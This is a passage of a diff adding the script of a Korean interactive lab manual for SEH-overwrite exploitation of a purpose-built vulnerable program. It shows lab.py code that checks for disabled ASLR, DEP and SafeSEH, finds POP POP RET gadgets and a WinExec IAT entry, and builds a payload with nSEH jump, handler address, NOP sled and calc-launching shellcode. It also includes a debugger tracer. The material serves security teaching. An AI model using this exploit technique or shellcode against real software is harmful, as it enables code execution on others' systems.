+ "<code>find_ppr()</code>, <code>find_import()</code> 의 내용은 공정 0-2 의 소스에 있다."] },
+
+check: { parts:[
+ [String.raw`PE.__init__`, "exe 파일의 헤더에서 CPU 종류, ImageBase, DllCharacteristics 를 읽는다"],
+ [String.raw`line(조건, 이름, ...)`, "조건이 참이면 [OK], 거짓이면 [NG] 로 한 줄 출력한다"],
+ [String.raw`dllchars & 0x40  /  & 0x100`, "ASLR(DYNAMIC_BASE), DEP(NX_COMPAT) 비트가 꺼져 있는지 본다"],
+ [String.raw`pe.safeseh()`, "SafeSEH 핸들러 표가 있는지 본다. 없어야 아무 주소나 Handler 로 쓸 수 있다"],
+ [String.raw`find_ppr`, "실행 가능한 섹션의 바이트를 훑어 pop, pop, ret 세 바이트가 이어진 곳을 모두 찾는다"],
+ [String.raw`image_base + va + i`, "파일 안 위치를 실행 시 주소로 바꾼다"],
+ [String.raw`find_import`, "임포트 표에서 WinExec 을 찾아 그 IAT 칸의 주소를 돌려준다"],
+],
+  file:"lab.py", fn:"PE 클래스 · cmd_check()", cut:true, code:String.raw`# --- PE 헤더에서 읽는 값들 (PE.__init__) ---
+pe  = struct.unpack_from("<I", d, 0x3C)[0]            # PE 헤더 위치
+self.machine    = struct.unpack_from("<H", d, pe + 4)[0]     # 0x14C = x86
+opt = pe + 24                                          # Optional Header
+self.image_base = struct.unpack_from("<I", d, opt + 28)[0]   # 0x400000
+self.dllchars   = struct.unpack_from("<H", d, opt + 70)[0]   # DllCharacteristics
+
+# --- 점검 (cmd_check) ---
+line(pe.machine == 0x14C,       "32비트(x86)", ...)
+line(pe.image_base == 0x400000, "Image base",  ...)
+line(not pe.dllchars & 0x40,    "ASLR 꺼짐",   ...)    # 0x40  = DYNAMIC_BASE
+line(not pe.dllchars & 0x100,   "DEP 꺼짐",    ...)    # 0x100 = NX_COMPAT
+has, count = pe.safeseh()                              # Load Config 의 SEHandlerTable / Count
+line(not has,                   "SafeSEH 꺼짐", ...)
+
+# --- POP POP RET 찾기 (PE.find_ppr) ---
+pops = set(range(0x58, 0x60)) - {0x5C}                 # 58~5F = pop eax..edi, 5C(pop esp) 제외
+for name, va, vsize, rptr, rsize, chars in self.sections:
+    if not chars & 0x20000000:                         # 실행 권한 있는 섹션만
+        continue
+    blob = self.d[rptr:rptr + min(vsize, rsize)]
+    for i in range(len(blob) - 2):
+        if blob[i + 2] == 0xC3 and blob[i] in pops and blob[i + 1] in pops:   # pop, pop, ret(C3)
+            found.append(self.image_base + va + i)     # 파일 위치 -> 실행 시 주소
+
+# --- WinExec IAT 칸 찾기 (PE.find_import) ---
+# 임포트 디렉터리의 각 DLL 항목에서 함수 이름을 차례로 비교하다가 "WinExec" 을 만나면
+return self.image_base + ft + 4 * i                    # ft = 그 DLL 의 IAT 시작, i = 몇 번째 함수`, pts:[
+ "<code>dumpbin /headers</code> 가 보여주는 것과 같은 값을 exe 파일에서 직접 읽는다. 빌드 옵션 <code>/DYNAMICBASE:NO</code>, <code>/NXCOMPAT:NO</code> 가 결국 DllCharacteristics 의 비트 두 개라는 걸 볼 수 있다.",
+ "POP POP RET 검색은 x32dbg 의 패턴 검색(<code>58 58 C3</code>)과 같은 일이다. 다만 58~5F 의 모든 조합을 찾는다.",
+ "가젯·IAT 주소가 매번 같은 이유: <code>image_base</code> 가 고정(00400000)이고 그 뒤 거리(va + i)는 파일에 박혀 있기 때문."] },
+
+boom: { parts:[
+ [String.raw`need(...)  ×2`, "저장된 OFFSET 과 PPR 주소를 꺼낸다"],
+ [String.raw`b"A" * off`, "nSEH 칸 직전까지 채운다"],
+ [String.raw`b"\xcc" * 4`, "nSEH 칸에 int3 4개. EIP 가 여기 오면 디버거가 멈춘다"],
+ [String.raw`struct.pack("<I", ppr)`, "Handler 칸에 PPR 주소를 메모리 순서(뒤집은 4바이트)로 넣는다"],
+ [String.raw`b"\x90" * 16`, "뒤쪽 여유 공간 (NOP)"],
+],
+  file:"lab.py", fn:"cmd_boom()", code:String.raw`def cmd_boom(args):
+    v = load_values()
+    off = need(v, "offset", "python lab.py offset <Handler 값>")
+    ppr = need(v, "ppr", "python lab.py set ppr <주소>")
+    data = b"A" * off + b"\xcc" * 4 + struct.pack("<I", ppr) + b"\x90" * 16
+    write_payload(data, "A*%d + CC CC CC CC + PPR" % off)`, pts:[
+ "<code>b\"A\" * off</code> 로 nSEH 직전까지 채우고, nSEH 칸에 <code>CC CC CC CC</code>, Handler 칸에 PPR 주소.",
+ "<code>struct.pack(\"&lt;I\", ppr)</code>: 00407420 을 메모리 순서 <code>20 74 40 00</code> 으로 바꾼다. 주소는 항상 이렇게 뒤집어 넣는다.",
+ "최종 페이로드와의 차이는 nSEH 가 jmp 가 아니라 int3 라는 것, 셸코드가 없다는 것뿐이다."] },
+
+exploit: { parts:[
+ [String.raw`build_shellcode(iat, exit_iat)`, "계산기를 띄우고 종료하는 기계어 27바이트를 만든다"],
+ [String.raw`xor eax,eax / push eax / push 'calc'`, "스택에 문자열 \"calc\" + 끝의 00 을 만든다"],
+ [String.raw`mov ecx,esp`, "그 문자열의 주소를 ecx 에 담는다"],
+ [String.raw`push 1 / push ecx`, "WinExec 의 인자 두 개(창 표시 방식, 명령 문자열)를 쌓는다"],
+ [String.raw`FF 15 + IAT`, "IAT 칸에 적힌 WinExec 을 호출한다"],
+ [String.raw`push 0 / FF 15 + ExitProcess IAT`, "ExitProcess(0) 으로 프로세스를 끝낸다. 예외로 끝내면 덮인 SEH 가 셸코드를 다시 불러 계산기가 반복해서 뜬다"],
+ [String.raw`nseh = b"\xeb\x06\x90\x90"`, "nSEH 칸: Handler 4바이트를 건너뛰는 짧은 점프"],
+ [String.raw`seh = struct.pack("<I", ppr)`, "Handler 칸: POP POP RET 주소"],
+ [String.raw`sled = b"\x90" * 16`, "점프가 착지할 NOP 16개"],
+ [String.raw`data = b"A" * off + nseh + seh + sled + sc`, "다섯 조각을 메모리에 놓일 순서대로 이어 붙인다"],
+],
+  file:"lab.py", fn:"build_shellcode() · cmd_exploit()", cut:true, code:String.raw`def build_shellcode(iat, exit_iat=None):
+    sc = b"\x31\xc0"                              # xor  eax, eax
+    sc += b"\x50"                                 # push eax          ; 문자열 끝 00
+    sc += b"\x68calc"                             # push 'calc'
+    sc += b"\x89\xe1"                             # mov  ecx, esp     ; ecx -> "calc"
+    sc += b"\x6a\x01"                             # push 1            ; SW_SHOWNORMAL
+    sc += b"\x51"                                 # push ecx          ; lpCmdLine
+    sc += b"\xff\x15" + struct.pack("<I", iat)    # call [WinExec]
+    if exit_iat:
+        sc += b"\x6a\x00"                              # push 0            ; exit code
+        sc += b"\xff\x15" + struct.pack("<I", exit_iat)  # call [ExitProcess]
+    else:
+        sc += b"\xcc"                             # int3 (ExitProcess 임포트가 없을 때만)
+    return sc
+
+def cmd_exploit(args):
+    v = load_values()
+    off = need(v, "offset", "python lab.py offset <Handler 값>")
+    ppr = need(v, "ppr", "python lab.py set ppr <주소>")
+    iat = need(v, "iat", "python lab.py set iat <주소>")
+    nseh = b"\xeb\x06\x90\x90"                    # jmp short +6 / nop / nop
+    seh = struct.pack("<I", ppr)                  # 리틀엔디안
+    sled = b"\x90" * 16
+    exit_iat = find_exit_iat()
+    sc = build_shellcode(iat, exit_iat)
+    data = b"A" * off + nseh + seh + sled + sc
+    write_payload(data, "최종 익스플로잇")`, pts:[
+ "핵심은 한 줄이다: <code>data = b\"A\" * off + nseh + seh + sled + sc</code>. 도면 B-1 의 칸 순서 그대로다.",
+ "<code>EB 06</code>: EB 는 짧은 점프, 06 은 “이 명령 끝에서 6바이트 앞으로”. 건너뛰는 6바이트 = <code>90 90</code>(2) + Handler 주소(4).",
+ "셸코드는 스택에 <code>\"calc\\0\"</code> 을 만들고(<code>push eax</code> 로 00, <code>push 'calc'</code>), WinExec(ecx, 1) 을 호출한다. 인자는 뒤에서부터 push 하므로 1 이 먼저다.",
+ "<code>FF 15</code> + IAT 주소 = <code>call dword ptr [IAT]</code>. 공정 3-3 에서 본 main 의 call 줄과 똑같은 바이트다.",
+ "끝은 <code>ExitProcess(0)</code> 이다. ExitProcess 의 IAT 주소는 <code>find_exit_iat()</code> 가 exe 에서 자동으로 찾는다. <code>int3</code> 같은 예외로 끝내면 안 되는 이유: SEH 체인의 첫 레코드가 여전히 우리가 덮은 것(Handler = PPR)이라, 예외가 나면 Windows 가 다시 PPR 을 부르고 셸코드가 처음부터 또 실행된다(계산기가 계속 뜬다).",
+ "x32dbg 공정 5-4 에서 이 주석과 디스어셈블리를 한 줄씩 맞춰 보면 된다."] },
+
+trace: { parts:[
+ [String.raw`CreateProcessW(..., DEBUG_ONLY_THIS_PROCESS, ...)`, "seh_lab.exe 를 디버그 대상으로 실행한다. 이후의 예외가 먼저 이 스크립트에 통보된다"],
+ [String.raw`WaitForDebugEvent`, "다음 사건(예외, 종료 등)이 날 때까지 기다린다"],
+ [String.raw`if code == 1:`, "예외일 때 예외 코드와 발생 주소를 꺼내 장면으로 출력한다"],
+ [String.raw`ContinueDebugEvent(pid, tid, cont)`, "프로그램을 다시 달리게 한다. cont 값으로 예외를 프로그램에 넘길지 정한다"],
+ [String.raw`seh_chain()`, "FS:[0] 에서 시작해 nSEH 를 따라가며 레코드(주소, nSEH, Handler)를 읽는다"],
+ [String.raw`rd(ppr, 1)  /  wr(ppr, b"\xcc")`, "PPR 주소의 바이트를 int3 로 바꿔 중단점을 만든다. 멈추면 원래 바이트로 되돌린다"],
+],
+  file:"lab.py", fn:"cmd_trace()", cut:true, code:String.raw`# 1) seh_lab.exe 를 '디버그 대상'으로 실행한다. x32dbg 가 파일을 여는 것과 같은 방식.
+k32.CreateProcessW(EXE, cmdline, None, None, False, DEBUG_ONLY_THIS_PROCESS, ...)
+
+# 2) 이벤트를 하나씩 받는다. 예외가 나면 Windows 가 프로그램보다 먼저 디버거에게 알려준다.
+while True:
+    k32.WaitForDebugEvent(ev, 8000)
+    code, pid, tid = struct.unpack_from("<III", ev, 0)
+    if code == 1:                                   # 예외 이벤트
+        exc, _, _, addr, nparam = struct.unpack_from("<IIQQI", ev, 16)   # 예외 코드, 난 주소
+        ...
+        chain = seh_chain(ht, ctx)                  # 지금의 SEH 체인을 읽어 출력
+        cont = 0x80010001                           # DBG_EXCEPTION_NOT_HANDLED = Shift+F9
+    k32.ContinueDebugEvent(pid, tid, cont)          # 계속 실행
+
+# 3) SEH 체인 읽기 = x32dbg SEH 탭이 하는 일
+def seh_chain(ht, ctx):
+    teb = fs_base(ht, ctx)                          # FS 세그먼트의 시작 주소 = TEB
+    out = []
+    rec = rd32(teb)                                 # FS:[0] = 첫 레코드 주소
+    while rec not in (None, 0xFFFFFFFF) and len(out) < 4:
+        nxt, hnd = rd32(rec), rd32(rec + 4)         # +0 = nSEH, +4 = Handler
+        out.append((rec, nxt, hnd))
+        rec = nxt                                   # 다음 레코드로
+    return out
+
+# 4) PPR 주소에 CC 를 써 넣어 중단점을 만든다 = x32dbg 의 F2
+orig = rd(ppr, 1)                                   # 원래 바이트(58)를 기억해 두고
+wr(ppr, b"\xcc")                                    # int3 로 바꾼다
+# ... 거기서 멈추면 원래 바이트로 되돌리고, 스택의 [esp] [esp+4] [esp+8] 을 읽어 출력`, pts:[
+ "디버거가 하는 일을 최소한으로 직접 구현한 것이다. F9 = <code>ContinueDebugEvent</code>, Shift+F9 = 같은 호출에 <code>DBG_EXCEPTION_NOT_HANDLED</code>.",
+ "<code>seh_chain()</code> 을 보면 SEH 체인의 정체가 드러난다: FS:[0] 에서 시작해 nSEH 를 따라가는 연결 리스트이고, 끝은 FFFFFFFF.",
+ "중단점의 정체도 보인다: 그 주소의 바이트를 잠깐 <code>CC</code> 로 바꿔 두는 것.",
+ "전체는 약 200줄이다(Windows API 선언이 대부분). 더 보려면 lab.py 에서 <code>def cmd_trace</code> 를 찾는다."] },
+
+reset: { parts:[
+ [String.raw`load_values()`, "values.json 을 읽어 사전으로 돌려준다. 파일이 없으면 빈 사전"],
+ [String.raw`save_values(v)`, "사전을 values.json 에 쓴다"],
+ [String.raw`cmd_reset()`, "values.json 을 지운다"],
+],
+  file:"lab.py", fn:"load_values() · save_values() · cmd_reset()", code:String.raw`VALUES = os.path.join(HERE, "values.json")
+
+def load_values():
+    if os.path.exists(VALUES):
+        with open(VALUES, "r", encoding="utf-8") as f:
+            return json.load(f)
+    return {}
+
+def save_values(v):
+    with open(VALUES, "w", encoding="utf-8") as f:
+        json.dump(v, f, indent=2)
+
+def cmd_reset(args):
+    if os.path.exists(VALUES):
+        os.remove(VALUES)`, pts:[
+ "offset / set 명령이 찾은 값을 <code>values.json</code> 에 적어 두고, bbcc / boom / exploit 이 다시 읽어 쓴다. 메모장으로 열어 볼 수 있다."] },
+};
+
+// ---------- 패턴 오프셋 계산 (lab.py 와 같은 방식) ----------
+function patternStr(n){let o="";const U="ABCDEFGHIJKLMNOPQRSTUVWXYZ",L="abcdefghijklmnopqrstuvwxyz",D="0123456789";
+  for(const a of U)for(const b of L)for(const c of D){o+=a+b+c;if(o.length>=n)return o.slice(0,n);}return o;}
+const PAT=patternStr(2000);
+function handlerOffset(hex){ if(!/^[0-9A-F]{8}$/.test(hex))return -1;
+  let s="";for(let i=6;i>=0;i-=2)s+=String.fromCharCode(parseInt(hex.substr(i,2),16)); return PAT.indexOf(s); }
+
+// ---------- 상태 ----------
+const KEY="seh_lab_manual_v1";
+let state={vals:{},done:{}};
+try{const s=JSON.parse(localStorage.getItem(KEY)||"null"); if(s&&s.vals&&s.done)state=s;}catch(e){}
+const openSrc={};
+function save(){try{localStorage.setItem(KEY,JSON.stringify(state));}catch(e){}}
+
+const NAMES={handler:"① Handler 값",rec:"② 레코드 주소",ppr:"③ PPR 주소",iat:"④ IAT 주소"};
+function validHex(v){return /^[0-9A-F]{1,8}$/.test(v||"");}
+function fill(str,forCopy){
+  let missing=false;
+  const out=str.replace(/\{\{(\w+)\}\}/g,(m,k)=>{
+    const v=state.vals[k];
+    if(validHex(v))return forCopy?v:'<span class="val">'+v+'</span>';
+    missing=true; return forCopy?"":'<span class="ph">'+NAMES[k]+'</span>';
+  });
+  return {text:out,missing};
+}
+function esc(s){return s.replace(/&/g,"&amp;").replace(/</g,"&lt;").replace(/>/g,"&gt;");}
+
+// ---------- 렌더 ----------
+const WHERE={cmd:["w-cmd","CMD"],dbg:["w-dbg","x32dbg"],win:["w-win","Windows"],you:["w-you","탐색기"]};
+function render(){
+  const root=document.getElementById("stages"); root.innerHTML="";
+  STAGES.forEach(st=>{
+    const sec=document.createElement("section"); sec.className="panel"; sec.id=st.id;
+    let h='<header><span class="tag">공정 '+st.no+'</span><h2>'+st.name+'</h2><span class="small" style="flex:1">'+st.goal+'</span><span class="mono small" data-cnt="'+st.id+'"></span></header><div class="body"><div class="flow">';
+    st.steps.forEach((sp,i)=>{
+      const id=st.no+"-"+(i+1), w=WHERE[sp.w], done=!!state.done[id];
+      h+='<div class="step'+(done?" done":"")+'" id="step-'+id+'"><div class="hd"><span class="no">'+id+'</span><span class="where '+w[0]+'">'+w[1]+'</span><span class="ttl">'+sp.t+'</span>'
+        +'<label class="chk"><input type="checkbox" data-step="'+id+'"'+(done?" checked":"")+'>완료</label></div><div class="bd">';
+      if(sp.d)h+='<div class="do">'+fill(sp.d).text+'</div>';
+      if(sp.c)sp.c.split("\n").forEach(line=>{
+        const f=fill(esc(line));
+        h+='<div class="cmd"><pre>'+f.text+'</pre><button data-copy="'+esc(line).replace(/"/g,"&quot;")+'">'+(f.missing?"값 먼저 입력":"복사")+'</button></div>';
+      });
+      (sp.src||[]).forEach(k=>{h+=srcBlock(k,id);});
+      if(sp.see||sp.out){h+='<div class="see"><b class="l">보여야 하는 것</b>'+(sp.see?fill(sp.see).text:"")+(sp.out?'<pre>'+esc(sp.out)+'</pre>':"")+'</div>';}
+      if(sp.why)h+='<div class="why"><b>왜?</b> '+sp.why+'</div>';
+      h+='</div></div>';
+      const last=i===st.steps.length-1;
+      if(sp.q){
+        h+='<div class="arrow"></div><div class="dec"><div class="dia">확인</div><span class="q">'+sp.q+'</span></div>';
+        h+='<div class="decline"><span>NO</span></div><div class="fix"><b class="l">아니면</b><ul>'+sp.no.map(x=>"<li>"+fill(x).text+"</li>").join("")+'</ul></div>';
+        h+='<div class="arrow"><span>YES</span></div>';
+      }else h+='<div class="arrow"></div>';
+      if(last){
+        const nx=STAGES[STAGES.indexOf(st)+1];
+        h+='<div class="endcap">'+(nx?'공정 '+st.no+' 끝 → <a href="#'+nx.id+'">공정 '+nx.no+' '+nx.name+'</a>':'실습 끝')+'</div>';
+      }
+    });
+    h+='</div></div>'; sec.innerHTML=h; root.appendChild(sec);
+  });
+  progress();
+}
+function hl(code){
+  return esc(code).split("\n").map(l=>l.replace(/(^|\s)(#|\/\/|;)(\s.*)?$/,(m,a,b,c)=>a+'<span class="cm">'+b+(c||"")+'</span>')).join("\n");
+}
+function srcBlock(k,id){
+  const s=SRC[k], key=id+":"+k, open=!!openSrc[key];
+  return '<details class="src" data-src="'+key+'"'+(open?" open":"")+'><summary>소스 보기'+(s.label?" · "+s.label:"")+' <span class="fn">'+s.file+' · '+s.fn+'</span></summary>'
+    +'<pre>'+hl(s.code)+'</pre>'
+    +(s.cut?'<div class="cut">발췌본이다. 오류 처리와 안내 출력은 생략했다. 전체는 '+s.file+' 에서 함수 이름으로 찾는다.</div>':'')
+    +'<table class="parts"><thead><tr><th>이 부분</th><th>하는 일</th></tr></thead><tbody>'+s.parts.map(x=>'<tr><td>'+esc(x[0])+'</td><td>'+x[1]+'</td></tr>').join("")+'</tbody></table>'
+    +'<div class="ptshd">읽는 포인트</div>'
+    +'<ul class="pts">'+s.pts.map(x=>"<li>"+x+"</li>").join("")+'</ul></details>';
+}
+function progress(){
+  const m=document.getElementById("master"); let tot=0,dn=0;
+  let h='<a class="term" href="#s0">시작</a>';
+  STAGES.forEach(st=>{
+    const n=st.steps.length, d=st.steps.filter((_,i)=>state.done[st.no+"-"+(i+1)]).length; tot+=n; dn+=d;
+    h+='<a href="#'+st.id+'" class="'+(d===n?"done":"")+'"><b>공정 '+st.no+'</b>'+st.name+'<span class="cnt">'+(d===n?"✔ ":"")+d+' / '+n+'</span></a>';
+    const c=document.querySelector('[data-cnt="'+st.id+'"]'); if(c)c.textContent=d+" / "+n+" 완료";
+  });
+  h+='<a class="term'+(dn===tot?" done":"")+'" href="#s6">calc!</a>';
+  m.innerHTML=h;
+  document.getElementById("totalbar").style.width=(tot?dn/tot*100:0)+"%";
+  document.getElementById("totaltxt").textContent=dn+" / "+tot;
+}
+function calcHints(){
+  const hv=state.vals.handler||"", ch=document.getElementById("c_handler");
+  if(hv.length===8){const o=handlerOffset(hv); ch.textContent=o>=0?("패턴 위치 "+o+" → OFFSET "+(o-4)):"패턴 값이 아님 (다시 읽기)"; ch.style.color=o>=0?"":"var(--ng)";}
+  else ch.textContent="";
+  const rv=state.vals.rec||"", cr=document.getElementById("c_rec");
+  renderMap();
+  cr.textContent=/^[0-9A-F]{8}$/.test(rv)?("레코드+8 = "+((parseInt(rv,16)+8)>>>0).toString(16).toUpperCase().padStart(8,"0")):"";
+}
+
+function renderMap(){
+  const hv=state.vals.handler||"", rv=state.vals.rec||"";
+  const ho=hv.length===8?handlerOffset(hv):-1, off=ho>=4?ho-4:272;
+  const rec=/^[0-9A-F]{8}$/.test(rv)?parseInt(rv,16):null;
+  const hx=n=>(n>>>0).toString(16).toUpperCase().padStart(8,"0");
+  const addr=d=>rec===null?("레코드 "+(d<0?"− 0x"+(-d).toString(16).toUpperCase():d>0?"+ "+d:"주소")):'<span class="val" style="background:#35507f">'+hx(rec+d)+'</span>';
+  const rows=[
+    ["+0 ~ +255", addr(-off), "char buf[256]", "아무도 (자리만 채움)", "'A'", "c-buf"],
+    ["+256 ~ +"+(off-1), addr(-off+256), "다른 지역변수 "+(off-256)+"바이트", "아무도", "'A'", "c-buf"],
+    ["<b>+"+off+" ~ +"+(off+3)+"</b>", addr(0), "<b>nSEH</b> (다음 레코드 주소)", "<b>CPU</b> — ret 뒤 여기부터 실행", "<code>EB 06 90 90</code>", "c-n"],
+    ["<b>+"+(off+4)+" ~ +"+(off+7)+"</b>", addr(4), "<b>Handler</b> (예외 처리 함수 주소)", "<b>Windows</b> — 예외 때 이 주소를 호출", "PPR 주소 (뒤집은 4바이트)", "c-h"],
+    ["+"+(off+8)+" ~", addr(8), "scopetable · trylevel · saved EBP · RET …", "<b>CPU</b> — jmp 가 여기로 옴", "NOP 16개 + 셸코드", "c-s"],
+  ];
+  document.getElementById("mapbody").innerHTML=rows.map(r=>'<tr class="'+r[5]+'"><td class="m">'+r[0]+'</td><td class="m">'+r[1]+'</td><td>'+r[2]+'</td><td>'+r[3]+'</td><td>'+r[4]+'</td></tr>').join("");
+  document.getElementById("mapnote").innerHTML=(rec===null?"기록표 ② 레코드 주소를 적으면 가운데 칸이 실제 주소로 바뀐다. ":"가운데 칸은 기록표 ② 로 계산한 실제 주소다. ")
+    +(ho>=4?"위치는 기록표 ① 로 계산한 OFFSET "+off+" 기준.":"위치는 이 빌드에서 확인된 OFFSET 272 기준(기록표 ① 을 적으면 내 값으로 다시 계산한다).");
+}
+
+// ---------- 이벤트 ----------
+["handler","rec","ppr","iat"].forEach(k=>{
+  const el=document.getElementById("v_"+k); el.value=state.vals[k]||"";
+  el.addEventListener("input",()=>{
+    const v=el.value.toUpperCase().replace(/^0X/,"").replace(/[^0-9A-F]/g,""); el.value=v;
+    state.vals[k]=v; save(); calcHints();
+  });
+  el.addEventListener("change",render);
+});
+document.addEventListener("change",e=>{
+  const id=e.target.dataset&&e.target.dataset.step; if(!id)return;
+  state.done[id]=e.target.checked; save();
+  document.getElementById("step-"+id).classList.toggle("done",e.target.checked); progress();
+});
+document.addEventListener("click",e=>{
+  const b=e.target.closest("button[data-copy]"); if(!b)return;
+  const f=fill(b.dataset.copy,true);
+  if(f.missing){
+    const k=(b.dataset.copy.match(/\{\{(\w+)\}\}/g)||[]).map(x=>x.slice(2,-2)).find(x=>!validHex(state.vals[x]));
+    const el=document.getElementById("v_"+k); if(el){el.focus();const lb=el.closest("label");lb.classList.add("need");setTimeout(()=>lb.classList.remove("need"),1500);}
+    return;
+  }
+  const ok=()=>{const t=b.textContent;b.textContent="복사됨";setTimeout(()=>b.textContent=t,900);};
+  if(navigator.clipboard&&navigator.clipboard.writeText)navigator.clipboard.writeText(f.text).then(ok,()=>legacy(f.text,ok)); else legacy(f.text,ok);
+});
+function legacy(text,ok){const ta=document.createElement("textarea");ta.value=text;document.body.appendChild(ta);ta.select();try{document.execCommand("copy");ok();}catch(e){}ta.remove();}
+document.addEventListener("toggle",e=>{
+  const d=e.target; if(d.dataset&&d.dataset.src)openSrc[d.dataset.src]=d.open;
+},true);
+document.getElementById("srcall").addEventListener("click",e=>{
+  const all=[...document.querySelectorAll("details.src")], open=all.some(d=>!d.open);
+  all.forEach(d=>{d.open=open;});
+  e.target.textContent=open?"소스 모두 접기":"소스 모두 펼치기";
+});
+document.getElementById("resetbtn").addEventListener("click",()=>{
+  if(!confirm("체크 표시와 기록표 값을 모두 지울까요?"))return;
+  state={vals:{},done:{}}; save();
+  ["handler","rec","ppr","iat"].forEach(k=>document.getElementById("v_"+k).value="");
+  calcHints(); render();
+});
+calcHints(); render();
+</script>
+</body>
+</html>
